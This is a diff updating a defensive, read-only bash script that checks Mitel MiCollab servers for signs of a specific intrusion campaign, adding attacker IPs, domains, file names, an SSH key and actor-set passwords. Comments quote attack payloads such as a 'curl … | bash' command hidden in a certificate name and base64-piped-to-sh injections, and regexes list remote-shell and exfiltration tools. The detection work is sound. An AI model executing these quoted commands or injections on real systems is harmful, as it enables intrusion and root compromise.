@@ -1,12 +1,16 @@
 #!/bin/bash
 #------------------------------------------------------------------------------
-# micollab-ioc-check.sh  v1.5  (2026-12-09)
+# micollab-ioc-check.sh  v1.7  (2026-12-11)
 #
 # Read-only compromise check for Mitel MiCollab (MSL) servers. It uses:
 #   [A] the indicators and artifacts published by Accenture APEX Labs for the
 #       MISA-2026-0012 (AWV) exploitation campaign:
 #       "When patch day comes too late: MiCollab flaws exploited before disclosure"
 #       https://accenture.github.io/cyber-intelligence/micollab-exploitation/
+#   [I] indicators from incident response on compromised MiCollab servers (Dec
+#       2026): .awvc cron beacon, awvhelp.jsp web shell, NuPoint
+#       installRecordingFile injection, fake collaboration servers whose
+#       certificate name is a shell command (root), Node.js root backdoor.
 #   [M] the MSL security checks used on site: installed packages, recent logins,
 #       root password logins and their sources, "PWD=/etc" entries in the
 #       secure logs, script files in /tmp, and Server Manager's
@@ -49,7 +53,7 @@
 #------------------------------------------------------------------------------
 set -u
 export LC_ALL=C
-VERSION="1.5"
+VERSION="1.7"
 PROG=${0##*/}
 SOURCE_URL="https://accenture.github.io/cyber-intelligence/micollab-exploitation/"
 
@@ -147,8 +151,33 @@ IOC_TOOL_FILE_RE='(^|/)(roast[^/]*\.py|mkccache\.py|testcreds2?\.py|relay_one\.e
 IOC_TMP_SCRIPT_RE='^/(tmp|var/tmp|dev/shm)/((c2?|if|r[0-9]+|z[0-9]+)\.sh|(a_scan|bn|h[0-9]+|i26711_[a-z]+|p[0-9]+|ssb)\.py)$'
 # Tools the actor ran on the MiCollab server (Impacket scripts included)
 TOOL_RE='(^|[/ ])(smbclient|ldapsearch|expect|sshpass|impacket[^ ]*|GetUserSPNs(\.py)?|secretsdump(\.py)?|ntlmrelayx(\.py)?)( |$)'
+
+#------------------------------------------------------------------------------
+# [I] Indicators from incident response on compromised MiCollab servers
+#     (Dec 2026): a NuPoint/AWC dropper with a per-minute cron beacon (.awvc),
+#     the awvhelp.jsp web shell, and root through fake collaboration servers
+#     whose TLS certificate name is a shell command, then a Node.js backdoor
+#     in a hidden folder under /root/.local/share.
+#------------------------------------------------------------------------------
+# Root operator / backdoor C2 (81.90.25.0/24), beacon C2, payload server, and
+# SSH pivot hosts of an earlier actor
+IR_IP_RE='81\.90\.25\.[0-9]{1,3}|216\.203\.20\.197|168\.100\.9\.153|91\.210\.109\.234|45\.150\.109\.247'
+# Backdoor C2 fallback domain and the Ethereum contract it reads its C2 from
+IR_DOMAIN_RE='aptinyourhousebaby\.shop|0x87672e84c9A96194642d1Dd2B7bB56359B567a1c'
+# Sources that exploited AWC / NuPoint (not Tor exits, which are shared)
+IR_EXPLOIT_SRC_RE='^(81\.90\.25\.[0-9]+|217\.156\.67\.106|185\.233\.166\.156|66\.232\.121\.113|204\.8\.96\.76|13\.140\.168\.109|23\.234\.72\.68|202\.67\.47\.27|45\.194\.92\.59|31\.220\.79\.206|38\.55\.97\.105|193\.24\.211\.122|178\.239\.16\.43|77\.91\.71\.3|5\.188\.86\.198|192\.255\.151\.208|5\.182\.206\.39|5\.104\.73\.212)$'
+# Beacon, web shell, staging and result file names
+IR_FILE_RE='(^|/)(\.awvc|\.awvres|\.awvm|\.awvo\.[0-9]+|awvr\.[0-9]+|\.?awvhelp\.jsp|\.ns3q|\.f2f\.sh|f2f\.log|\.t\.sh|\.t\.log|\.?s[12]\.sh|s[12]\.run|zzres\.txt|zs4_[^/]*\.txt|k8884\.sh|k8675\.sh|p52bae4cb\.shtml|pfc7d2ece\.shtml|o74618\.txt|o30342\.txt|o96561\.txt)$'
+# Root Node.js backdoor: folder, script, config, service and autostart names
+IR_BACKDOOR_RE='(^|/)(\.7d1ulz6g|\.92au5uib|\.vp1pwrzu|\.z0s7pkdl|\.xk0c535syg\.js|\.ceqd2ipxv4\.js|\.aekcdowh957v|\.97pnhrqlqt\.js|\.6law8tepa8\.js|\.7ug2agzgayn1|\.32e057|\.367a3f|(7826691f5eba|7e4d0f33441e|1c08648b4888|c1e2ed306d9a|0299e5b58b7a)\.service|(6dd67c1f3fd6|e4f4f6e11af6|f543464d456c|223dbd6e2181|5998572cb9f6)\.desktop)$'
+IR_BACKDOOR_STR='\.7d1ulz6g|\.92au5uib|\.xk0c535syg|\.ceqd2ipxv4|\.97pnhrqlqt|\.6law8tepa8'
+# The dropper's SSH key (comment awv-persist)
+IR_SSH_KEY='AAAAC3NzaC1lZDI1NTE5AAAAIBayirQ3BpSyIrITRYKFZKAe88LnRNmRPvHLAhfmaFHb'
+# Strings in crontabs, logs and history: the beacon, the web shell, the SSH
+# key comment, and the C2 URL paths
+IR_STR_RE='\.awvc|awvhelp\.jsp|awv-persist|/beat\?h=|/f/(master|s1|s2|scan3|files2|tch)\.sh'
 # Shell history / command lines worth flagging
-CMD_RE="$IOC_IP_RE|$IOC_DOMAIN_RE|$IOC_PATH_RE|$EGRESS_RE|$MAVEN_RE|/dev/tcp/|nohup |curl[^|;]*(-T|--upload-file|-X ?PUT)|smbclient|ldapsearch|sshpass|(^|[|;&(] *)expect |impacket|GetUserSPNs|roast[a-z]*\.py|mkccache|testcreds|relay_one|relay\.py|a_scan\.py|i26711_|ssb\.py"
+CMD_RE="$IR_IP_RE|$IR_DOMAIN_RE|$IR_STR_RE|$IR_BACKDOOR_STR|$IOC_IP_RE|$IOC_DOMAIN_RE|$IOC_PATH_RE|$EGRESS_RE|$MAVEN_RE|/dev/tcp/|nohup |curl[^|;]*(-T|--upload-file|-X ?PUT)|smbclient|ldapsearch|sshpass|(^|[|;&(] *)expect |impacket|GetUserSPNs|roast[a-z]*\.py|mkccache|testcreds|relay_one|relay\.py|a_scan\.py|i26711_|ssb\.py"
 
 #------------------------------------------------------------------------------
 # Output helpers
@@ -245,7 +274,7 @@ if [ -z "$MasVersion" ] && [ "$FORCE" -eq 0 ]; then
   exit 9
 fi
 say "Script          : $PROG v$VERSION"
-say "Indicators      : [A] Accenture APEX Labs, $SOURCE_URL; [M] MSL security checks"
+say "Indicators      : [A] Accenture APEX Labs, $SOURCE_URL; [M] MSL security checks; [I] incident response on compromised MiCollab servers (Dec 2026)"
 say "Host            : $(hostname -f 2>/dev/null || hostname)"
 say "MiCollab        : ${MasVersion:-unknown}"
 say "OS / kernel     : $(cat /etc/redhat-release 2>/dev/null) / $(uname -r)"
@@ -330,8 +359,12 @@ if [ ${#WEBLOGS[@]} -gt 0 ]; then
       }'
   done > "$WEBALL.tmp"
   working "Sorting $(wc -l < "$WEBALL.tmp") web requests"
-  sort -t'|' -k1,1n "$WEBALL.tmp" > "$WEBALL"; rm -f "$WEBALL.tmp"
+  # The live access_log and its rotated copy can hold the same lines: count
+  # each request once (same second, source, method, URI, status and UA)
+  sort -t'|' -k1,1n "$WEBALL.tmp" | "$AWK" -F'|' '!seen[$1 FS $2 FS $3 FS $4 FS $5 FS $6]++' > "$WEBALL"
+  web_dups=$(( $(wc -l < "$WEBALL.tmp") - $(wc -l < "$WEBALL") )); rm -f "$WEBALL.tmp"
   progress_done
+  [ "$web_dups" -gt 0 ] && say "Duplicates      : $web_dups web log line(s) found in more than one file (live and rotated copy) counted once"
   bad=$(awk -F'|' '$1==""' "$WEBALL" | wc -l)
   if [ "$bad" -gt 0 ]; then
     awk -F'|' '$1==""{c[$7]++} END{for(f in c) print c[f], f}' "$WEBALL" | sort -rn > "$EV/weblogs-skipped-lines.txt"
@@ -379,13 +412,26 @@ fi
 grep_logs "$MAVEN_RE" "$EV/ioc-maven.txt" "Logs: Maven downloads (4/4)"
 [ -s "$EV/ioc-maven.txt" ] && { finding HIGH IOC-NET "repo1.maven.org in logs: the actor downloaded JDBC drivers from Maven Central for its database-dump tooling"; sample "$EV/ioc-maven.txt"; }
 
-sock > "$EV/connections.txt"
-if grep -E -q "$IOC_IP_RE" "$EV/connections.txt"; then
-  finding CRIT IOC-NET "LIVE connection to the actor's server right now"; grep -E "$IOC_IP_RE" "$EV/connections.txt" | tee -a "$REPORT"
+# [I] C2, payload server and backdoor indicators in every log under /var/log
+# and the NuPoint / AWC logs (cron runs of .awvc, curl to the C2, the beacon)
+IR_LOGS=(); for d in /usr/vm/log /usr/awc/log; do [ -d "$d" ] && while IFS= read -r f; do IR_LOGS+=("$f"); done < <(find "$d" -type f -size -2G 2>/dev/null); done
+{ grep_logs "$IR_IP_RE|$IR_DOMAIN_RE|$IR_STR_RE|$IR_BACKDOOR_STR" "$EV/ir.tmp" "Logs: incident-response indicators"; cat "$EV/ir.tmp"
+  for f in "${IR_LOGS[@]+"${IR_LOGS[@]}"}"; do zcat_all "$f" | grep -E -n -- "$IR_IP_RE|$IR_DOMAIN_RE|$IR_STR_RE|$IR_BACKDOOR_STR" | sed "s|^|${f}:|"; done
+} 2>/dev/null | grep -Ev "^$OUT" > "$EV/ir-indicators-in-logs.txt"; rm -f "$EV/ir.tmp"
+if [ -s "$EV/ir-indicators-in-logs.txt" ]; then
+  finding CRIT IR-NET "Backdoor / beacon indicators in logs (81.90.25.x, 216.203.20.197, 168.100.9.153, .awvc, awvhelp.jsp, /beat?h=, /f/master.sh ...): $(wc -l < "$EV/ir-indicators-in-logs.txt") lines. Your own searches for these names (grep, ss) also match: check each line."
+  sample "$EV/ir-indicators-in-logs.txt" 10
 else
-  finding OK IOC-NET "No live connection to the actor's servers"
+  finding OK IR-NET "No backdoor / beacon indicators (81.90.25.x, 216.203.20.197, 168.100.9.153, .awvc, awvhelp.jsp) in logs"
 fi
-grep -E -q "$IOC_IP_RE|$IOC_DOMAIN_RE" /etc/hosts /etc/resolv.conf 2>/dev/null && finding CRIT IOC-NET "Actor IP/domain in /etc/hosts or /etc/resolv.conf"
+
+sock > "$EV/connections.txt"
+if grep -E -q "$IOC_IP_RE|$IR_IP_RE" "$EV/connections.txt"; then
+  finding CRIT IOC-NET "LIVE connection (or one that just closed) to an actor server right now"; grep -E "$IOC_IP_RE|$IR_IP_RE" "$EV/connections.txt" | tr -s ' ' | tee -a "$REPORT"
+else
+  finding OK IOC-NET "No live connection to the actors' servers"
+fi
+grep -E -q "$IOC_IP_RE|$IOC_DOMAIN_RE|$IR_IP_RE|$IR_DOMAIN_RE" /etc/hosts /etc/resolv.conf 2>/dev/null && finding CRIT IOC-NET "Actor IP/domain in /etc/hosts or /etc/resolv.conf"
 # Accenture: a victim's MiCollab held round-the-clock HTTPS to the actor server
 awk '/ESTAB/ { if ($1=="tcp" || $1=="tcp6") print $5, $7; else print $5, $6 }' "$EV/connections.txt" \
   | sed -E 's/^\[::ffff:([0-9.]+)\]/\1/' | grep -Ev '^(10\.|127\.|192\.168\.|172\.(1[6-9]|2[0-9]|3[01])\.|169\.254\.|\[?::1|\[?fe80|\[?fd)' > "$EV/outbound-public.txt"
@@ -464,6 +510,40 @@ if [ -s "$EV/web-server-manager.raw" ]; then
   awk -F'|' '{print $2}' "$EV/web-server-manager.raw" | sort | uniq -c | sort -rn | head -n 10 | sed 's/^/        sources: /' | tee -a "$REPORT"
 fi
 rm -f "$EV/web-server-manager.raw"
+# [I] Exact indicators from compromised MiCollab servers (Dec 2026)
+# 4.6 The actor's vcs_call command injection: a shell substitution in legid
+# (legid=$( (echo <base64>|base64 -d|sh) 2>&1 | curl ... ))
+win 'tolower($4) ~ /\/awcuser\/+cgi-bin\/+vcs_call/ && tolower($4) ~ /legid=[^&]*(\$\(|%24%28|%24\()/' | fmt > "$EV/web-vcs-call-legid-injection.txt"
+if [ -s "$EV/web-vcs-call-legid-injection.txt" ]; then
+  finding HIGH AWV-INJECT "$(wc -l < "$EV/web-vcs-call-legid-injection.txt") vcs_call request(s) with a shell command in legid (the actor's AWV injection payload)"
+  sample "$EV/web-vcs-call-legid-injection.txt" 5
+fi
+# 4.7 The actor's AWV probe markers: registeredList.cgi?name=awvprobe,
+# vcs_call ...call_callid=awvpoc, and the "awv-probe" user agent
+win 'tolower($4 " " $6) ~ /awvprobe|awvpoc|awv-probe/' | fmt > "$EV/web-awv-probe-markers.txt"
+if [ -s "$EV/web-awv-probe-markers.txt" ]; then
+  finding HIGH AWV-TOOL "$(wc -l < "$EV/web-awv-probe-markers.txt") request(s) with the actor's AWV probe markers (awvprobe, awvpoc, 'awv-probe' user agent)"
+  sample "$EV/web-awv-probe-markers.txt" 8
+fi
+# 4.8 The awvhelp.jsp web shell (planted into Tomcat contexts such as
+# /portal/, /awcwss/, /npm-pwg/, /MiCollabMeeting/)
+win 'tolower($4) ~ /\/\.?awvhelp\.jsp/' | fmt > "$EV/web-awvhelp.txt"
+if [ -s "$EV/web-awvhelp.txt" ]; then
+  if awk '$5 ~ /^2/' "$EV/web-awvhelp.txt" | grep -q .; then
+    finding CRIT WEBSHELL-LOG "awvhelp.jsp web shell ANSWERED 2xx: $(awk '$5 ~ /^2/' "$EV/web-awvhelp.txt" | wc -l) of $(wc -l < "$EV/web-awvhelp.txt") request(s). Requests from 127.0.0.1 mean code was already running on the server."
+    awk '$5 ~ /^2/' "$EV/web-awvhelp.txt" | head -n 10 | cut -c1-300 | sed 's/^/        /' | tee -a "$REPORT"
+  else
+    finding INFO WEBSHELL-LOG "$(wc -l < "$EV/web-awvhelp.txt") probe(s) for the awvhelp.jsp web shell, none answered 2xx"
+    sample "$EV/web-awvhelp.txt" 3
+  fi
+fi
+# 4.9 Addresses that exploited AWC / NuPoint on compromised servers (Tor exits
+# left out: they are shared)
+win '$2 ~ /'"$IR_EXPLOIT_SRC_RE"'/' | fmt > "$EV/web-known-exploit-sources.txt"
+if [ -s "$EV/web-known-exploit-sources.txt" ]; then
+  finding HIGH IR-SOURCE "$(wc -l < "$EV/web-known-exploit-sources.txt") request(s) from addresses that exploited AWC / NuPoint on compromised MiCollab servers: $(awk '{print $3}' "$EV/web-known-exploit-sources.txt" | sort | uniq -c | sort -rn | head -n 8 | awk '{printf "%s%s (%s)", (NR>1?", ":""), $2, $1}')"
+  sample "$EV/web-known-exploit-sources.txt" 8
+fi
 
 #------------------------------------------------------------------------------
 # 5. Web shell and Java tooling on disk
@@ -516,6 +596,123 @@ if [ "$QUICK" -eq 0 ]; then
   else
     finding OK WEBSHELL-DISK "No files named shell.asp / shell.jsp"
   fi
+fi
+
+#------------------------------------------------------------------------------
+# 5b. [I] Persistence and root backdoor found on compromised MiCollab servers
+#     (exact names, strings and addresses only)
+#------------------------------------------------------------------------------
+section "5b. Persistence and root backdoor"
+# 5b.1 Crontabs: the .awvc beacon, the awvhelp.jsp re-copy, the /beat
+# heartbeat and the actors' servers
+mkdir -p "$EV/crontabs"
+: > "$EV/cron-hits.txt"
+for f in /var/spool/cron/* /etc/crontab /etc/cron.d/*; do
+  [ -f "$f" ] || continue
+  cp -p -- "$f" "$EV/crontabs/$(echo "${f#/}" | tr / _)" 2>/dev/null
+  grep -HnE -- "$IR_STR_RE|$IR_BACKDOOR_STR|$IR_IP_RE|$IR_DOMAIN_RE|$IOC_IP_RE" "$f" >> "$EV/cron-hits.txt" 2>/dev/null
+done
+if [ -s "$EV/cron-hits.txt" ]; then
+  finding CRIT CRON "Crontab entries with the actor's beacon / backdoor (.awvc, awvhelp.jsp, /beat?h=, the backdoor folder, the actors' servers)"
+  sample "$EV/cron-hits.txt" 15
+else
+  finding OK CRON "No beacon / backdoor entries in crontabs"
+fi
+# 5b.2 The actor's files by name, in the places they were found: the beacon,
+# web shell, staging scripts, and scripts / command output in the AWC slides
+# folder; plus the XSL the actor replaced (marker NEXRA_RCE)
+: > "$EV/ir-files.txt"
+for d in /usr/awc/data /var/tmp /tmp /dev/shm /home/tomcat /home/e-smith/awc/slides /var/lib/tomcat*/webapps /usr/share/tomcat*/webapps /opt/intertel/*/webapps; do
+  [ -d "$d" ] || continue
+  find "$d" -xdev -maxdepth 4 -type f 2>/dev/null | grep -E -- "$IR_FILE_RE" >> "$EV/ir-files.txt"
+done
+[ -d /home/e-smith/awc/slides ] && find /home/e-smith/awc/slides -xdev -type f -iname '*.xsl' -exec grep -l 'NEXRA_RCE' {} + 2>/dev/null >> "$EV/ir-files.txt"
+sort -u -o "$EV/ir-files.txt" "$EV/ir-files.txt"
+if [ -s "$EV/ir-files.txt" ]; then
+  finding CRIT IR-FILE "The actor's files (.awvc, awvhelp.jsp, .awvm, .ns3q, .f2f.sh, s1.sh, zzres.txt, k8884.sh, p52bae4cb.shtml, NEXRA_RCE XSL ...): $(wc -l < "$EV/ir-files.txt") (copied to evidence/files)"
+  sample "$EV/ir-files.txt" 15
+  while IFS= read -r f; do preserve "$f"; done < "$EV/ir-files.txt"
+else
+  finding OK IR-FILE "None of the actor's known file names in their known places"
+fi
+# 5b.3 Root Node.js backdoor: its known folder, script, service and autostart
+# names, or its C2 (Ethereum contract, fallback domain) inside a file
+: > "$EV/backdoor-hits.txt"
+for h in /root /home/* /var/lib/*; do
+  for d in "$h/.local/share" "$h/.config/systemd/user" "$h/.config/autostart"; do
+    [ -d "$d" ] || continue
+    find "$d" -maxdepth 3 2>/dev/null | grep -E -- "$IR_BACKDOOR_RE" >> "$EV/backdoor-hits.txt"
+    find "$d" -maxdepth 3 -type f -size -5M \( -name '*.js' -o -name '*.service' -o -name '*.desktop' \) -exec grep -lE -- "$IR_DOMAIN_RE|$IR_BACKDOOR_STR" {} + 2>/dev/null >> "$EV/backdoor-hits.txt"
+  done
+done
+sort -u -o "$EV/backdoor-hits.txt" "$EV/backdoor-hits.txt"
+if [ -s "$EV/backdoor-hits.txt" ]; then
+  finding CRIT BACKDOOR "The root Node.js backdoor: known folder / script / service / autostart names, or its C2 inside a file"
+  sample "$EV/backdoor-hits.txt" 15
+  while IFS= read -r f; do [ -f "$f" ] && preserve "$f"; done < "$EV/backdoor-hits.txt"
+else
+  finding OK BACKDOOR "No known backdoor folders, scripts, services or autostart entries"
+fi
+# 5b.4 The dropper's SSH key (comment awv-persist)
+find /root /home /var/lib /usr/awc /opt/intertel /var/tmp /tmp -xdev -maxdepth 5 -name 'authorized_keys*' -type f -exec grep -HnE "awv-persist|$IR_SSH_KEY" {} + 2>/dev/null > "$EV/ssh-key-hits.txt"
+if [ -s "$EV/ssh-key-hits.txt" ]; then
+  finding CRIT SSH-KEY "The dropper's SSH key (awv-persist) in authorized_keys"; sample "$EV/ssh-key-hits.txt" 10
+  cut -d: -f1 "$EV/ssh-key-hits.txt" | sort -u | while IFS= read -r f; do preserve "$f"; done
+else
+  finding OK SSH-KEY "The dropper's SSH key (awv-persist) is not in any authorized_keys"
+fi
+# 5b.5 Fake collaboration servers pointing at the actor (read-only query of
+# every PostgreSQL database that has intl_collaboration_servers). They re-run
+# the attacker's certificate command as root at every restart.
+psql_ro() {  # db sql
+  if have psql; then
+    su -s /bin/sh postgres -c "psql -X -A -t -F '|' -d '$1' -c \"$2\"" 2>/dev/null \
+      || psql -X -A -t -F '|' -U postgres -h 127.0.0.1 -d "$1" -c "$2" 2>/dev/null
+  fi
+}
+: > "$EV/collab-servers.txt"
+if have psql; then
+  for db in $(psql_ro postgres "select datname from pg_database where not datistemplate"); do
+    t=$(psql_ro "$db" "select table_schema||'.'||table_name from information_schema.tables where table_name='intl_collaboration_servers'" | head -n1)
+    [ -n "$t" ] && psql_ro "$db" "select * from $t" | sed "s|^|$db.$t: |" >> "$EV/collab-servers.txt"
+  done
+  if [ -s "$EV/collab-servers.txt" ]; then
+    grep -E -- "$IR_IP_RE|p\\\$\(date" "$EV/collab-servers.txt" > "$EV/collab-servers-bad.txt"
+    if [ -s "$EV/collab-servers-bad.txt" ]; then
+      finding CRIT COLLAB-SRV "intl_collaboration_servers rows pointing at the actor (81.90.25.x, p\$(date +%s)): root runs the attacker's command at every restart. Do NOT restart MiCollab services before these rows and the imported certificates are removed."
+      sample "$EV/collab-servers-bad.txt" 10
+    else
+      finding OK COLLAB-SRV "intl_collaboration_servers: $(wc -l < "$EV/collab-servers.txt") row(s), none pointing at the actor (evidence/collab-servers.txt)"
+    fi
+  else
+    finding INFO COLLAB-SRV "Could not read intl_collaboration_servers (table not found or psql access refused). Check it by hand."
+  fi
+  # AWC user passwords the actor's scripts set and look for (edib.user_profile)
+  n=$(psql_ro edib "select count(*) from user_profile where password in ('V3ilAccess!2026','AwvEject!ZCKQAO')" | head -n1)
+  case "$n" in ''|0) ;; *) finding CRIT AWC-PASSWD "$n AWC user(s) in edib.user_profile have a password the actor's scripts set (V3ilAccess!2026 / AwvEject!ZCKQAO)" ;; esac
+fi
+# 5b.6 Certificates whose name is the actor's command, imported by root
+# (e-smith-bg: "Successfully added SSL certificate [x;curl -skf 81.90.25.14:8000|bash;#...]")
+MSGLOGS=(); for f in /var/log/messages*; do [ -f "$f" ] && MSGLOGS+=("$f"); done
+: > "$EV/keystore-cn-injection.txt"
+[ ${#MSGLOGS[@]} -gt 0 ] && zcat_all "${MSGLOGS[@]}" | grep -E 'added SSL certificate' \
+  | grep -E -- "curl[^]]*\|[[:space:]]*(ba)?sh|$IR_IP_RE" > "$EV/keystore-cn-injection.txt"
+if [ -s "$EV/keystore-cn-injection.txt" ]; then
+  finding CRIT KEYSTORE "Certificate(s) named 'curl ... | bash' imported into the keystore by root ($(wc -l < "$EV/keystore-cn-injection.txt") times): the fake collaboration-server route to root"
+  sample "$EV/keystore-cn-injection.txt" 10
+else
+  finding OK KEYSTORE "No certificates named 'curl ... | bash' imported (/var/log/messages)"
+fi
+# 5b.7 NuPoint pwg log: the dropper in the "recording file" name
+# ("Install recording file 2;echo <base64>|base64 -d|sh", "...;curl ...")
+: > "$EV/nupoint-recording-injection.txt"
+for d in /usr/vm/log/pwg /var/log/pwg; do
+  [ -d "$d" ] || continue
+  for f in "$d"/*; do [ -f "$f" ] && zcat_all "$f" | grep -an -i 'install recording file' | grep -aE -- "base64 +-d|\|[[:space:]]*(ba)?sh|curl|wget|$IR_IP_RE|$IR_STR_RE" | sed "s|^|$f:|"; done
+done | cut -c1-500 > "$EV/nupoint-recording-injection.txt"
+if [ -s "$EV/nupoint-recording-injection.txt" ]; then
+  finding CRIT NUPOINT "The actor's dropper in NuPoint recording file names (installRecordingFile command injection, run as npmsoap): $(wc -l < "$EV/nupoint-recording-injection.txt") lines"
+  sample "$EV/nupoint-recording-injection.txt" 8
 fi
 
 #------------------------------------------------------------------------------
@@ -592,11 +789,15 @@ for p in /proc/[0-9]*; do
   # tools such as MobaXterm run "while true; do ... /proc/meminfo" loops)
   echo "$cmd" | grep -Eq "/dev/tcp/|(nohup |while true).*(curl|wget|/dev/tcp|nc |ncat|socat|python|perl|bash -i)|curl .*(-T|PUT)|$IOC_IP_RE|$IOC_DOMAIN_RE|$EGRESS_RE|roast|mkccache|testcreds|relay_one|relay\.py|ntlmrelay|a_scan|i26711_|ssb\.py" && why+="cmdline "
   case "$cwd" in /tmp*|/var/tmp*|/dev/shm*|*pictures*) why+="cwd=$cwd ";; esac
+  # [I] The root Node.js backdoor (known folder / script names), the beacon
+  # and the actors' servers
+  echo "$exe $cmd" | grep -Eq -- "$IR_BACKDOOR_STR" && why+="backdoor "
+  echo "$cmd" | grep -Eq -- "$IR_IP_RE|$IR_DOMAIN_RE|$IR_STR_RE" && why+="cmdline "
   [ -n "$why" ] && printf '%s pid=%s user=%s exe=%s :: %s\n' "$why" "$pid" "$(stat -c %U "$p" 2>/dev/null)" "$exe" "$cmd" >> "$EV/proc-suspicious.txt"
 done
 if [ -s "$EV/proc-suspicious.txt" ]; then
-  if grep -Eq '^(tool |cmdline )|cmdline|pictures' "$EV/proc-suspicious.txt"; then
-    finding CRIT PROC "Processes matching the actor's tooling (smbclient/ldapsearch/expect/sshpass/Impacket, /dev/tcp probes, nohup loops, PUT uploads, or running in a pictures folder)"
+  if grep -Eq '^(tool |cmdline )|cmdline|pictures|backdoor' "$EV/proc-suspicious.txt"; then
+    finding CRIT PROC "Processes matching the actors' tooling (the Node.js root backdoor, the .awvc beacon or the actors' servers, smbclient/ldapsearch/expect/sshpass/Impacket, /dev/tcp probes, nohup loops, PUT uploads, or running in a pictures folder)"
   else
     finding WARN PROC "Processes running from temp directories"
   fi
@@ -871,6 +1072,8 @@ Checks Accenture recommends that this script cannot do on the MiCollab server:
        - bursts of hundreds of short HTTPS uploads over several hours
        - TLS certificate SHA-256 $IOC_CERT_SHA256
        - JARM $IOC_JARM (supporting only)
+       - [I] 81.90.25.0/24 (root operator and backdoor C2, TCP/443 and 8000), 216.203.20.197 (/cmd /out /beat),
+         168.100.9.153 (/f/*.sh, /out), aptinyourhousebaby.shop, public Ethereum RPC nodes (backdoor C2 lookup)
   3. Domain controllers: MiCollab's LDAP connector account authenticating to many domain controllers
      within minutes, LDAPS directory exports, a network logon over an SMB admin share, and bursts of
      RC4 Kerberos service-ticket requests (Kerberoasting).
@@ -883,6 +1086,8 @@ Checks Accenture recommends that this script cannot do on the MiCollab server:
 
 Indicators: [A] Accenture APEX Labs, $SOURCE_URL
             [M] MSL security checks (logins, root password logins, PWD=/etc, /tmp scripts, SSH access)
+            [I] Incident response on compromised MiCollab servers, Dec 2026 (.awvc beacon, awvhelp.jsp, NuPoint
+                installRecordingFile, fake collaboration servers + certificate-name injection, Node.js root backdoor)
 EOF
 
 # Pack the evidence
